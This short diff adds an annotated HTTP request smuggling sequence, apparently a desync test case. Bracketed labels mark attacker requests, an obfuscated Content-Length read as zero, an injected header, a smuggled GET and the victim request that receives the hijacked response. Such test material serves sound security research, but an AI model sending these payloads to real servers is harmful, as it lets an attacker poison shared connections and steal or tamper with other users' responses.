@@ -1,0 +1,18 @@
+{[!!!attacker!!!]POST /nul HTTP/1.1
+Content-Length:
+ 39[!!!hidden - obfuscated - interpret 0 content length!!!]
+
+}[!!!recv early response 1!!!]{[!!!attacker!!!]POST / HTTP/1.1
+Content-Length: 64[!!!visible!!!]
+[!!!inject new header!!!]X: FooBarBaz
+
+GET / HTTP/1.1
+Host: <redacted>
+
+GET /wrtz HTTP/1.1
+Foo: bar}{[!!!invalid request, discard bytes!!!]
+
+}{[!!!victim!!!]GET / HTTP/1.1
+Host: <redacted>
+
+}[!!!recv response 2 here!!!]{
